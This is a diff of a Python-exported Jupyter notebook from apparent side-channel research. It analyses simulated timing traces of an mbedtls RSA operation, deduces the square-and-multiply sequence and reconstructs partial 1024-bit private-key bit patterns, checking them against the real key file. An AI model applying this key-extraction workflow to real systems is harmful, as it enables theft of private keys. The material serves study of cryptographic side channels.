@@ -13,8 +13,7 @@ import os
 import importlib
 def reload_module(module):
     importlib.reload(module)
-sys.path.append("graph")
-from graph import extract,raw,correlate,label_relate
+from victim_graph import extract,raw,correlate,label_relate
 print(extract.Point.all_subclasses())
 
 
@@ -22,7 +21,7 @@ print(extract.Point.all_subclasses())
 
 # 
 
-# In[2]:
+# In[16]:
 
 
 reload_module(extract)
@@ -34,10 +33,10 @@ extract.FullPoint.ABNORMAL_TIMING=1000
 extract.FullPoint.ABNORMAL_DELTA=300,400
 extract.FullPoint.ABNORMAL_AVERAGE=500
 data_rec=extract.DataRecord("../m5out_ll/real-fs-ta")
-data_rec.load("datarec_run6.json")
+data_rec.load("datarec_run6.drec")
 
 
-# In[3]:
+# In[6]:
 
 
 extract.FullPoint.Y_FUNCTION=lambda self: sum(self.timing_averages)
@@ -46,13 +45,13 @@ extract.FullPoint.Y_FUNCTION=lambda self: sum(self.timing_averages)
 
 # 
 
-# In[4]:
+# In[7]:
 
 
 #data_rec.save("datarec.json")
 
 
-# In[5]:
+# In[8]:
 
 
 raw.LENGTH_INCH=200
@@ -62,7 +61,7 @@ raw.PT_SIZE=100
 #raw.draw(data_rec)
 
 
-# In[6]:
+# In[9]:
 
 
 import mbedtls
@@ -74,17 +73,17 @@ def _y(p):
 x_vec,y_vecs=mbedtls.sample(data_rec,y=_y,delta_avg_factor=delta_avg_factor)
 
 
-# In[7]:
+# In[79]:
 
 
 import mbedtls
 reload_module(mbedtls)
 promi={"0x38":1*delta_avg_factor, "0x346":0.5*delta_avg_factor}
 peaks=mbedtls.window_detect(x_vec,y_vecs,prominence=promi,min_distance=90*32/delta_avg_factor)
-mpoints,ROI=mbedtls.peaks_to_m_list(x_vec,y_vecs,peaks,"0x38","0x346",proxy_wnd=0.1e7)
+mpoints,ROI,mpoints_y=mbedtls.peaks_to_m_list(x_vec,y_vecs,peaks,"0x38","0x346",proxy_wnd=0.1e7)
 
 
-# In[8]:
+# In[67]:
 
 
 import mbedtls
@@ -93,38 +92,60 @@ reload_module(mbedtls)
 correct=0
 _round=math.floor
 orginal_SM="MSSMMSMSSMMSMSSMMSSMMSSSSMSSMSSSMMMSSMMSMSSMMMSSMSSSSSMSSSSMMSMSMSMSMSSSMSMMMMSMMSSSSMMMSSMSMMMSMSMMSMSSSMMSMSMMSSMSMSMMMSSMMMMSMMSSSSSSMSSSMSMMSMSSSMMMSSMSSMSSMSMSMSMMMMSMSSSMSSSSSMSMSSMMSSMMMMMMSMSMSMSMSMMMMMSSMMMMMMSMSSSMSSMMMMSSSMMSSSMMMSMMMSSSSSMMMMMMSSSSSSSMSMSMMMMMSSMMMMMMMMSSMSMMSSS"
-deducted_sm,Mlen,Slen=mbedtls.SM_series_deduction(mpoints[1:-1],_round=_round,correct=correct)
+Mpoints=mpoints[0:]
+deducted_sm,Mlen,Slen=mbedtls.SM_series_deduction(Mpoints,_round=_round,correct=correct)
 print(deducted_sm)
 print(orginal_SM)
 print("M:",orginal_SM.count("M"),deducted_sm.count("M"))
 print("S:",orginal_SM.count("S"),deducted_sm.count("S"))
 print("totalbit:",deducted_sm.count("M")*6+deducted_sm.count("S"))
-mbedtls.draw(data_rec,x_vec,y_vecs,peaks,ROI=ROI,m_points=mpoints[1:-1],series_sm=deducted_sm,Slen=Slen,Mlen=Mlen)
+mbedtls.draw(data_rec,x_vec,y_vecs,peaks,zoom_x=[0.04,0.99],
+             ROI=ROI,m_points=Mpoints,series_sm=deducted_sm,Slen=Slen,Mlen=Mlen)
 
 
-# In[21]:
+# In[41]:
+
+
+import mbedtls
+reload_module(mbedtls)
+pem_priv_key=mbedtls.PEM_to_private_key("../mnt/private.pem")
+
+
+# In[53]:
 
 
 import mbedtls
 reload_module(mbedtls)
 keys=mbedtls.SM_series_to_keys(deducted_sm,1024)
-pem_priv_key=mbedtls.PEM_to_private_key("../mnt/private.pem")
-print(keys)
+for k in keys:
+    print(len(k),k)
+    print("real","".join(["0"]*((len(k)-len(pem_priv_key))))+pem_priv_key)
 print("count:",mbedtls.count_possible_keys(keys))
 print(pem_priv_key)
 match=mbedtls.check_match(pem_priv_key,keys)
 print("match:",match)
 print(match)
-print("".join(["0"]*((len(match)-len(pem_priv_key))))+pem_priv_key)
+print("0"*((len(match)-len(pem_priv_key)))+pem_priv_key)
 
 
-# In[25]:
+# In[52]:
 
 
 import mbedtls
 reload_module(mbedtls)
-keys=["001XXXXX001XXXXX1XXXXX01XXXXX001XXXXX1XXXXX01XXXXX001XXXXX1XXXXX001XXXXX1XXXXX00001XXXXX001XXXXX0001XXXXX1XXXXX1XXXXX001XXXXX1XXXXX01XXXXX001XXXXX1XXXXX1XXXXX001XXXXX000001XXXXX00001XXXXX1XXXXX01XXXXX01XXXXX01XXXXX01XXXXX0001XXXXX01XXXXX1XXXXX1XXXXX1XXXXX01XXXXX1XXXXX00001XXXXX1XXXXX1XXXXX001XXXXX01XXXXX1XXXXX1XXXXX01XXXXX01XXXXX1XXXXX01XXXXX0001XXXXX1XXXXX01XXXXX01XXXXX1XXXXX001XXXXX01XXXXX01XXXXX1XXXXX1XXXXX001XXXXX1XXXXX1XXXXX1XXXXX01XXXXX1XXXXX0000001XXXXX0001XXXXX01XXXXX1XXXXX01XXXXX0001XXXXX1XXXXX1XXXXX001XXXXX001XXXXX001XXXXX01XXXXX01XXXXX01XXXXX1XXXXX1XXXXX1XXXXX01XXXXX0001XXXXX000001XXXXX01XXXXX001XXXXX1XXXXX001XXXXX1XXXXX1XXXXX1XXXXX1XXXXX1XXXXX01XXXXX01XXXXX01XXXXX01XXXXX01XXXXX1XXXXX1XXXXX1XXXXX1XXXXX001XXXXX1XXXXX1XXXXX1XXXXX1XXXXX1XXXXX01XXXXX0001XXXXX001XXXXX1XXXXX1XXXXX1XXXXX0001XXXXX1XXXXX0001XXXXX1XXXXX1XXXXX01XXXXX1XXXXX1XXXXX000001XXXXX1XXXXX1XXXXX1XXXXX1XXXXX1XXXXX00000001XXXXX01XXXXX01XXXXX1XXXXX1XXXXX1XXXXX1XXXXX001XXXXX1XXXXX1XXXXX1XXXXX1XXXXX1XXXXX1XXXXX1XXXXX001XXXXX01XXXXX1XXXXX0001"]
+#keys=["001XXXXX001XXXXX1XXXXX01XXXXX001XXXXX1XXXXX01XXXXX001XXXXX1XXXXX001XXXXX1XXXXX00001XXXXX001XXXXX0001XXXXX1XXXXX1XXXXX001XXXXX1XXXXX01XXXXX001XXXXX1XXXXX1XXXXX001XXXXX000001XXXXX00001XXXXX1XXXXX01XXXXX01XXXXX01XXXXX01XXXXX0001XXXXX01XXXXX1XXXXX1XXXXX1XXXXX01XXXXX1XXXXX00001XXXXX1XXXXX1XXXXX001XXXXX01XXXXX1XXXXX1XXXXX01XXXXX01XXXXX1XXXXX01XXXXX0001XXXXX1XXXXX01XXXXX01XXXXX1XXXXX001XXXXX01XXXXX01XXXXX1XXXXX1XXXXX001XXXXX1XXXXX1XXXXX1XXXXX01XXXXX1XXXXX0000001XXXXX0001XXXXX01XXXXX1XXXXX01XXXXX0001XXXXX1XXXXX1XXXXX001XXXXX001XXXXX001XXXXX01XXXXX01XXXXX01XXXXX1XXXXX1XXXXX1XXXXX01XXXXX0001XXXXX000001XXXXX01XXXXX001XXXXX1XXXXX001XXXXX1XXXXX1XXXXX1XXXXX1XXXXX1XXXXX01XXXXX01XXXXX01XXXXX01XXXXX01XXXXX1XXXXX1XXXXX1XXXXX1XXXXX001XXXXX1XXXXX1XXXXX1XXXXX1XXXXX1XXXXX01XXXXX0001XXXXX001XXXXX1XXXXX1XXXXX1XXXXX0001XXXXX1XXXXX0001XXXXX1XXXXX1XXXXX01XXXXX1XXXXX1XXXXX000001XXXXX1XXXXX1XXXXX1XXXXX1XXXXX1XXXXX00000001XXXXX01XXXXX01XXXXX1XXXXX1XXXXX1XXXXX1XXXXX001XXXXX1XXXXX1XXXXX1XXXXX1XXXXX1XXXXX1XXXXX1XXXXX001XXXXX01XXXXX1XXXXX0001"]
 for p in keys:
     print(mbedtls.total_known_bit(p),"/ 1024")
-mbedtls.recover_key_from_pattern("../mnt/public.pem",keys)
+mbedtls.public_numbers("../mnt/public.pem")
+
+
+# In[85]:
+
+
+import mbedtls
+reload_module(mbedtls)
+mbedtls.HEIGHT_INCH=2
+mbedtls.draw_sm_window(data_rec,zoom_x=[0.04,0.99],
+             m_points=Mpoints,m_points_label="0x346",
+             series_sm=deducted_sm,Slen=Slen,Mlen=Mlen,filename="sm_decode.svg")
 
